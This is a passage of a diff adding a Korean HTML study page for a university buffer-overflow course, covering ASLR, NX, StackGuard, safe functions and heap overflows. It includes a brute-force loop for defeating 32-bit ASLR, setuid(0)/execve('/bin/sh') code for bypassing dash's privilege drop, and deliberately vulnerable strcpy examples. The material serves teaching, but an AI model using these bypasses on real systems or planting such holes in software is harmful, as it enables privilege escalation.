+              <rect x="300" y="96" width="40" height="22" fill="#26324d" stroke="#4a5a7a"/><text x="320" y="112" fill="#e5e9f0" font-size="10" text-anchor="middle">ebx</text>
+              <line x1="230" y1="154" x2="300" y2="154" stroke="#38bdf8" stroke-width="1.3" marker-end="url(#arI)"/>
+              <rect x="300" y="144" width="40" height="22" fill="#26324d" stroke="#4a5a7a"/><text x="320" y="160" fill="#e5e9f0" font-size="10" text-anchor="middle">ecx</text>
+              <rect x="300" y="48" width="40" height="22" fill="#26324d" stroke="#4a5a7a"/><text x="320" y="64" fill="#e5e9f0" font-size="10" text-anchor="middle">eax=11</text>
+              <rect x="300" y="190" width="40" height="22" fill="#26324d" stroke="#4a5a7a"/><text x="320" y="206" fill="#e5e9f0" font-size="10" text-anchor="middle">edx=0</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 09 -->
+    <section id="s09">
+      <div class="sec-head"><span class="sec-num">09</span><h2>대응책 개요 &amp; 개발자 접근</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Countermeasures 전체 지도 <span class="tag">slide 31</span></h3>
+        <div class="tbl-wrap"><table>
+          <thead><tr><th>계층</th><th>대응책</th><th>아이디어</th></tr></thead>
+          <tbody>
+            <tr><td rowspan="1"><strong>Developer</strong></td><td>안전한 함수 사용</td><td>길이를 확인하는 함수/라이브러리로 교체 (9절)</td></tr>
+            <tr><td rowspan="3"><strong>OS</strong></td><td>ASLR</td><td>스택/주소를 매번 랜덤화 (10절)</td></tr>
+            <tr><td>Shell Program Defense</td><td>set-uid 시 권한 하락 (11절)</td></tr>
+            <tr><td>Non-Executable Stack (NX)</td><td>스택을 실행 불가로 표시 (12절)</td></tr>
+            <tr><td><strong>Compiler</strong></td><td>StackGuard</td><td>RET 아래 랜덤 canary를 두고 종료 전 검사 (13절)</td></tr>
+          </tbody>
+        </table></div>
+      </div>
+
+      <div class="card">
+        <h3>Developer's Approaches <span class="tag">slide 32–33</span></h3>
+        <div class="split">
+          <div class="desc">
+            <h4>(1) 길이를 직접 지정하는 함수 사용</h4>
+            <p>사용자가 길이를 정하게 두지 말고 <strong>개발자가 n을 지정</strong>하는 함수를 쓴다.</p>
+            <div class="tbl-wrap"><table>
+              <thead><tr><th>위험</th><th>안전(길이 지정)</th></tr></thead>
+              <tbody>
+                <tr><td class="mono">strcpy</td><td class="mono">strncpy(…, n)</td></tr>
+                <tr><td class="mono">strcat</td><td class="mono">strncat(…, n)</td></tr>
+                <tr><td class="mono">sprintf</td><td class="mono">snprintf(…, size, …)</td></tr>
+                <tr><td class="mono">gets</td><td class="mono">fgets(…, size, …)</td></tr>
+              </tbody>
+            </table></div>
+          </div>
+          <div class="desc">
+            <h4>(2) 안전한 라이브러리 / 언어</h4>
+            <ul>
+              <li><strong>libsafe</strong> — 표준 위험 함수의 안전판(경계 검사 수행)</li>
+              <li><strong>libmib</strong> — 고정 길이 버퍼 대신 "무제한" 문자열 개념 지원</li>
+              <li>선택할 수 있다면 <strong>더 안전한 언어</strong> 사용</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 10 -->
+    <section id="s10">
+      <div class="sec-head"><span class="sec-num">10</span><h2>OS (1) — ASLR</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Principle of ASLR <span class="tag">slide 34</span></h3>
+        <p>ASLR(Address Space Layout Randomization)은 코드가 메모리에 올라올 때마다 <strong>스택 시작 위치를 랜덤화</strong>한다.</p>
+        <div class="svg-wrap">
+          <svg viewBox="0 0 560 190" xmlns="http://www.w3.org/2000/svg">
+            <defs><marker id="arJ" markerWidth="9" markerHeight="9" refX="4" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#fbbf24"/></marker></defs>
+            <rect x="20" y="30" width="160" height="50" fill="#1e2a44" stroke="#4a5a7a" rx="4"/><text x="100" y="52" fill="#e5e9f0" font-size="11" text-anchor="middle">코드 로드 때마다</text><text x="100" y="68" fill="#e5e9f0" font-size="11" text-anchor="middle">스택 주소가 바뀜</text>
+            <line x1="100" y1="80" x2="100" y2="105" stroke="#fbbf24" stroke-width="2" marker-end="url(#arJ)"/>
+            <rect x="20" y="105" width="160" height="40" fill="#232d44" stroke="#4a5a7a" rx="4"/><text x="100" y="130" fill="#e5e9f0" font-size="11" text-anchor="middle">스택 주소 추측 어려움</text>
+            <line x1="200" y1="125" x2="250" y2="125" stroke="#fbbf24" stroke-width="2" marker-end="url(#arJ)"/>
+            <rect x="255" y="105" width="285" height="40" fill="#232d44" stroke="#4a5a7a" rx="4"/><text x="397" y="130" fill="#e5e9f0" font-size="11" text-anchor="middle">%ebp·악성코드 주소 추측 어려움</text>
+          </svg>
+        </div>
+        <div class="callout key">앞의 공격은 "주소가 매번 같다"는 전제(<code class="inline">randomize_va_space=0</code>)에 의존했다. ASLR은 바로 그 전제를 깬다.</div>
+      </div>
+
+      <div class="card">
+        <h3>ASLR Working — 레벨별 동작 <span class="tag">slide 35–36</span></h3>
+        <div class="split">
+          <div class="desc">
+<pre><code><span class="c-kw">void</span> <span class="c-fn">main</span>() {
+  <span class="c-kw">char</span> x[<span class="c-num">12</span>];
+  <span class="c-kw">char</span> *y = <span class="c-fn">malloc</span>(<span class="c-kw">sizeof</span>(<span class="c-kw">char</span>)*<span class="c-num">12</span>);
+  <span class="c-fn">printf</span>(<span class="c-str">"x (stack): 0x%x\n"</span>, x);
+  <span class="c-fn">printf</span>(<span class="c-str">"y (heap) : 0x%x\n"</span>, y);
+}</code></pre>
+          </div>
+          <div class="desc">
+            <div class="tbl-wrap"><table>
+              <thead><tr><th>va_space</th><th>효과</th></tr></thead>
+              <tbody>
+                <tr><td class="mono">0</td><td>랜덤화 없음 — stack/heap 주소 매번 동일</td></tr>
+                <tr><td class="mono">1</td><td>stack만 랜덤화 (heap 고정)</td></tr>
+                <tr><td class="mono">2</td><td>stack + heap 모두 랜덤화</td></tr>
+              </tbody>
+            </table></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>ASLR: Defeat It — brute force <span class="tag">slide 37–39</span></h3>
+        <p>ASLR을 켠(<code class="inline">=2</code>) 상태라도, 32비트에서는 무차별 대입으로 뚫릴 수 있음을 보인다(한계 시연).</p>
+<pre><code><span class="c-com"># 취약 프로그램을 무한 루프로 반복 실행</span>
+<span class="c-kw">while</span> [ <span class="c-num">1</span> ]; <span class="c-kw">do</span>
+   value=$(( value + <span class="c-num">1</span> ))
+   ./stack
+<span class="c-kw">done</span></code></pre>
+        <div class="callout warn"><strong>32비트 한계:</strong> 스택 엔트로피가 19비트뿐 → 가능한 base 주소가 2^19 = 524,288가지. 무차별 대입으로 소진 가능. 실제로 <strong>약 19분</strong> 돌린 뒤 셸 획득(약 12,524회 시도). → 64비트에서는 엔트로피가 커서 훨씬 어렵다.</div>
+      </div>
+    </section>
+
+    <!-- 11 -->
+    <section id="s11">
+      <div class="sec-head"><span class="sec-num">11</span><h2>OS (2) — Shell Program Defense</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>dash/bash의 권한 하락과 우회 <span class="tag">slide 40–42</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p><strong>dash 셸의 대응책:</strong> EUID ≠ RUID이면 권한을 떨어뜨린다.</p>
+            <ul>
+              <li>set-uid 프로세스를 non-setuid로 바꿈 (EUID를 RUID로 설정 → 권한 하락)</li>
+              <li>따라서 셸이 떠도 root가 아니라 원래 사용자 권한</li>
+            </ul>
+            <h4>우회 아이디어</h4>
+            <p>셸을 실행하기 <strong>전에</strong> 실제 사용자 ID(RUID)를 0으로 만든다 → <code class="inline">setuid(0)</code>를 셸코드 맨 앞에 넣는다.</p>
+          </div>
+          <div class="desc">
+            <p>C로 본 우회:</p>
+<pre><code><span class="c-kw">int</span> <span class="c-fn">main</span>() {
+  <span class="c-kw">char</span> *argv[<span class="c-num">2</span>];
+  argv[<span class="c-num">0</span>] = <span class="c-str">"/bin/sh"</span>;
+  argv[<span class="c-num">1</span>] = NULL;
+  <span class="c-fn">setuid</span>(<span class="c-num">0</span>);   <span class="c-com">// RUID를 0으로</span>
+  <span class="c-fn">execve</span>(<span class="c-str">"/bin/sh"</span>, argv, NULL);
+  <span class="c-kw">return</span> <span class="c-num">0</span>;
+}</code></pre>
+            <div class="callout key">셸코드 맨 앞에 <code class="inline">setuid(0)</code>에 해당하는 몇 줄(eax·ebx를 0으로 만들고 <code class="inline">int 0x80</code>)을 덧붙이면 dash의 권한 하락을 무력화할 수 있다.</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 12 -->
+    <section id="s12">
+      <div class="sec-head"><span class="sec-num">12</span><h2>OS (3) — Non-executable Stack (NX)</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>NX bit 원리 &amp; 한계 <span class="tag">slide 43–44</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p><strong>NX bit</strong>(No-eXecute)는 CPU 기능으로 코드와 데이터를 분리해, 특정 메모리 영역(스택 등)을 <strong>실행 불가</strong>로 표시한다.</p>
+            <ul>
+              <li>스택에 코드를 올려도 CPU가 실행을 거부 → 전형적 셸코드 주입 무력화</li>
+              <li><code class="inline">gcc -z execstack</code>이면 실행 가능(공격 성공), <code class="inline">-z noexecstack</code>이면 <strong>Segmentation fault</strong></li>
+            </ul>
+            <div class="callout warn"><strong>한계:</strong> 스택에 코드를 올리지 않고, 이미 존재하는 라이브러리 코드로 흐름을 돌리는 <span style="color:var(--red)">Return-to-libc</span> 기법으로 우회된다(별도 챕터).</div>
+          </div>
+          <div class="desc">
+<pre><code>$ gcc <span class="c-hl">-z execstack</span> shellcode.c
+$ a.out
+$ ← Got a new shell!
+
+$ gcc <span class="c-hl">-z noexecstack</span> shellcode.c
+$ a.out
+Segmentation fault (core dumped)</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 13 -->
+    <section id="s13">
+      <div class="sec-head"><span class="sec-num">13</span><h2>Compiler — StackGuard (Canary)</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Stack Guard 원리 <span class="tag">slide 45–46</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>컴파일러가 함수에 <strong>canary(카나리)</strong> 코드를 자동 삽입한다.</p>
+            <ul>
+              <li>랜덤 비밀값(Guard)을 <strong>스택 밖 안전한 곳</strong>에 보관하고, 같은 값을 <strong>RET 바로 아래</strong> 스택에도 둔다.</li>
+              <li>함수 종료 직전 두 값을 비교: 같으면 정상 <code class="inline">return</code>, 다르면 <code class="inline">exit(1)</code>.</li>
+              <li>오버플로우가 RET를 덮으려면 반드시 canary도 덮게 되므로 값이 어긋나 탐지된다.</li>
+            </ul>
+            <div class="callout key">gcc는 StackGuard를 구현해 두었다(기본 켜짐). 그래서 실습에서 <code class="inline">-fno-stack-protector</code>로 <strong>일부러 꺼서</strong> 공격을 재현한 것이다.</div>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 320 240" xmlns="http://www.w3.org/2000/svg">
+              <rect x="70" y="30" width="180" height="32" fill="#1e2a44" stroke="#4a5a7a"/><text x="160" y="51" fill="#e5e9f0" font-size="11" text-anchor="middle">Return Address</text>
+              <rect x="70" y="62" width="180" height="40" fill="#2a3b5e" stroke="#fbbf24" stroke-width="2"/><text x="160" y="86" fill="#fbbf24" font-size="12" text-anchor="middle" font-weight="bold">Guard (canary)</text>
+              <rect x="70" y="102" width="180" height="28" fill="#232d44" stroke="#4a5a7a"/><text x="160" y="121" fill="#e5e9f0" font-size="11" text-anchor="middle">buffer[11]</text>
+              <rect x="70" y="130" width="180" height="50" fill="#232d44" stroke="#4a5a7a" stroke-dasharray="3"/><text x="160" y="160" fill="#9aa5b8" font-size="11" text-anchor="middle">⋮</text>
+              <rect x="70" y="180" width="180" height="28" fill="#232d44" stroke="#4a5a7a"/><text x="160" y="199" fill="#e5e9f0" font-size="11" text-anchor="middle">buffer[0]</text>
+              <text x="30" y="46" fill="#9aa5b8" font-size="10">High</text>
+              <text x="30" y="198" fill="#9aa5b8" font-size="10">Low</text>
+              <text x="160" y="228" fill="#fbbf24" font-size="10" text-anchor="middle">RET 덮으려면 canary부터 깨짐</text>
+            </svg>
+          </div>
+        </div>
+        <div class="callout"><code class="inline">./prog hello</code> → "Returned Properly" (정상). <code class="inline">./prog hello0000000000</code>처럼 넘치면 → <strong>*** stack smashing detected ***: terminated</strong>.</div>
+      </div>
+    </section>
+
+    <!-- 14 -->
+    <section id="s14">
+      <div class="sec-head"><span class="sec-num">14</span><h2>Heap Overflow</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Overflow Types &amp; Programs/Processes <span class="tag">slide 48–49</span></h3>
+        <div class="split">
+          <div class="desc">
+            <h4>오버플로우 종류</h4>
+            <ul>
+              <li><strong>스택 영역</strong>: 리턴 주소 / 프레임(베이스) 포인터 / longjump 버퍼 덮기</li>
+              <li><strong>힙 영역</strong>: 동적 할당 메모리 덮기</li>
+              <li><strong>함수 포인터</strong> 덮기 (stack·heap·data 어디서든)</li>
+            </ul>
+          </div>
+          <div class="desc">
+            <p>프로세스 이미지: 위에서부터 Kernel / Stack(↓) / Spare / Heap(↑) / Global Data / Program Machine Code / PCB. 프로그램 파일의 코드·전역데이터가 메모리에 매핑된다.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Heap Overflow 특징 <span class="tag">slide 50–51</span></h3>
+        <div class="split">
+          <div class="desc">
+            <ul>
+              <li>공격 버퍼가 <strong>힙</strong>에 위치 (보통 코드 영역 위쪽, 동적 자료구조용)</li>
+              <li><strong>리턴 주소가 없다</strong> → 제어 흐름을 쉽게 가로채지 못함</li>
+              <li>대신 <strong>함수 포인터</strong>, 취약 함수 <code class="inline">gets()</code>, 또는 <strong>관리 자료구조(메타데이터)</strong>를 조작</li>
+            </ul>
+          </div>
+          <div class="desc">
+<pre><code><span class="c-kw">int</span> <span class="c-fn">bof</span>(<span class="c-kw">char</span> *str) {
+   <span class="c-kw">char</span> *buffer;
+   buffer = <span class="c-fn">malloc</span>(<span class="c-kw">sizeof</span>(<span class="c-kw">char</span>)*<span class="c-num">25</span>);
+   <span class="c-fn">strcpy</span>(buffer, str);  <span class="c-com">// heap overflow</span>
+   <span class="c-kw">return</span> <span class="c-num">1</span>;
+}</code></pre>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Exploiting Heap-Based Buffer Overflow <span class="tag">slide 52</span></h3>
+        <div class="split">
+          <div class="desc">
+            <p>연결 리스트 노드의 <code class="inline">pre</code>/<code class="inline">next</code> 포인터(메타데이터)를 덮으면, 노드 제거 코드가 공격자가 원하는 메모리 쓰기를 수행하게 만들 수 있다.</p>
+<pre><code><span class="c-kw">struct</span> Node {
+   <span class="c-kw">struct</span> Node *next;
+   <span class="c-kw">struct</span> Node *pre;
+};
+<span class="c-com">// 리스트에서 노드 p 제거</span>
+q = p->pre;        <span class="c-com">// ❶</span>
+q->next = p->next; <span class="c-com">// ❷</span></code></pre>
+            <div class="callout">buffer(Address A: 0x804B2220)가 노드 p(Address B: 0x804B22C0) 아래에 있어, 넘치면 p의 포인터들을 덮어쓴다 → ❶❷ 수행 시 임의 주소에 임의 값 쓰기로 악용.</div>
+          </div>
+          <div class="svg-wrap">
+            <svg viewBox="0 0 360 240" xmlns="http://www.w3.org/2000/svg">
+              <defs><marker id="arK" markerWidth="8" markerHeight="8" refX="7" refY="4" orient="auto"><path d="M0,0 L8,4 L0,8 z" fill="#9aa5b8"/></marker></defs>
+              <rect x="60" y="30" width="180" height="26" fill="#2a3b5e" stroke="#4a5a7a"/><text x="150" y="48" fill="#e5e9f0" font-size="11" text-anchor="middle">pre</text>
+              <rect x="60" y="56" width="180" height="26" fill="#2a3b5e" stroke="#4a5a7a"/><text x="150" y="74" fill="#e5e9f0" font-size="11" text-anchor="middle">next</text>
+              <rect x="60" y="130" width="180" height="60" fill="#232d44" stroke="#38bdf8"/><text x="150" y="165" fill="#e5e9f0" font-size="11" text-anchor="middle">buffer</text>
+              <text x="20" y="72" fill="#9aa5b8" font-size="10">p→</text>
+              <text x="20" y="165" fill="#9aa5b8" font-size="10">buf→</text>
+              <line x1="245" y1="69" x2="300" y2="69" stroke="#9aa5b8" marker-end="url(#arK)"/><text x="248" y="64" fill="#38bdf8" font-size="9">B:0x804B22C0</text>
+              <line x1="245" y1="160" x2="300" y2="160" stroke="#9aa5b8" marker-end="url(#arK)"/><text x="248" y="155" fill="#38bdf8" font-size="9">A:0x804B2220</text>
+              <path d="M150,130 L150,84" fill="none" stroke="#f87171" stroke-width="1.5" stroke-dasharray="3" marker-end="url(#arK)"/>
+              <text x="150" y="215" fill="#f87171" font-size="10" text-anchor="middle">넘침 → pre/next 덮어쓰기</text>
+            </svg>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 15 -->
+    <section id="s15">
+      <div class="sec-head"><span class="sec-num">15</span><h2>요약 &amp; Appendix</h2></div>
+      <div class="sec-divider"></div>
+
+      <div class="card">
+        <h3>Summary — Buffer Overflows <span class="tag">slide 53</span></h3>
+        <div class="summary-grid">
+          <div class="summary-item"><div class="n">01</div><h4>Stack-based (stack smashing)</h4><p>지역 버퍼를 넘쳐 RA를 덮는 고전적 공격 = stack overflow.</p></div>
+          <div class="summary-item"><div class="n">02</div><h4>Data-based</h4><p>데이터 영역을 겨냥한 공격.</p></div>
+          <div class="summary-item"><div class="n">03</div><h4>Heap-based</h4><p>더 고급. 시스템·라이브러리 버전에 크게 의존.</p></div>
+          <div class="summary-item"><div class="n">04</div><h4>Attack 흐름</h4><p>거리(Task A) + 주소(Task B) + NOP sled + 셸코드 → RA 덮기.</p></div>
+          <div class="summary-item"><div class="n">05</div><h4>대응책</h4><p>개발자(안전함수)·OS(ASLR·NX·shell defense)·컴파일러(StackGuard).</p></div>
+          <div class="summary-item"><div class="n">06</div><h4>우회</h4><p>NX → Return-to-libc, ASLR(32bit) → brute force, dash → setuid(0).</p></div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>Appendix — x86-64 레지스터 <span class="tag">slide 62</span></h3>
+        <div class="tbl-wrap"><table>
+          <thead><tr><th>64bit</th><th>32bit</th><th>16bit</th><th>8bit</th></tr></thead>
+          <tbody>
+            <tr><td class="mono">RAX</td><td class="mono">EAX</td><td class="mono">AX</td><td class="mono">AH/AL</td></tr>
+            <tr><td class="mono">RBX</td><td class="mono">EBX</td><td class="mono">BX</td><td class="mono">BH/BL</td></tr>
+            <tr><td class="mono">RCX</td><td class="mono">ECX</td><td class="mono">CX</td><td class="mono">CH/CL</td></tr>
+            <tr><td class="mono">RDX</td><td class="mono">EDX</td><td class="mono">DX</td><td class="mono">DH/DL</td></tr>
+            <tr><td class="mono">RBP/RSP</td><td class="mono">EBP/ESP</td><td class="mono">BP/SP</td><td class="mono">BPL/SPL</td></tr>
+            <tr><td class="mono">R8~R15</td><td class="mono">R8D~</td><td class="mono">R8W~</td><td class="mono">R8L~</td></tr>
+          </tbody>
+        </table></div>
+        <p class="sub" style="color:var(--text-mute);margin-top:8px">※ 본 자료의 공격 실습은 모두 x86-32 기준. 64비트는 레지스터 확장(R-prefix)과 더 큰 ASLR 엔트로피가 특징.</p>
+      </div>
+    </section>
+
+    <footer>
+      System Security · Ch 7: Buffer Overflow Attacks &nbsp;|&nbsp; Seungsoo Lee, Dept. of CSE, Incheon National University (CCLAB)<br>
+      오프라인 완전 독립 학습 정리 파일 · 외부 CDN/라이브러리 없음 · 모든 그래프 인라인 SVG
+    </footer>
+  </main>
+</div>
+<script>
+  // 스크롤스파이 — 현재 보고 있는 섹션을 TOC에 표시
+  (function () {
+    var links = Array.prototype.slice.call(document.querySelectorAll('.toc a'));
+    var sections = links.map(function (a) {
+      return document.querySelector(a.getAttribute('href'));
+    });
+    function onScroll() {
+      var pos = window.scrollY + 120;
+      var currentIdx = 0;
+      for (var i = 0; i < sections.length; i++) {
+        if (sections[i] && sections[i].offsetTop <= pos) currentIdx = i;
+      }
+      links.forEach(function (l, i) {
+        l.classList.toggle('active', i === currentIdx);
+      });
+    }
+    window.addEventListener('scroll', onScroll, { passive: true });
+    onScroll();
+  })();
+</script>
+</body>
+</html>
+
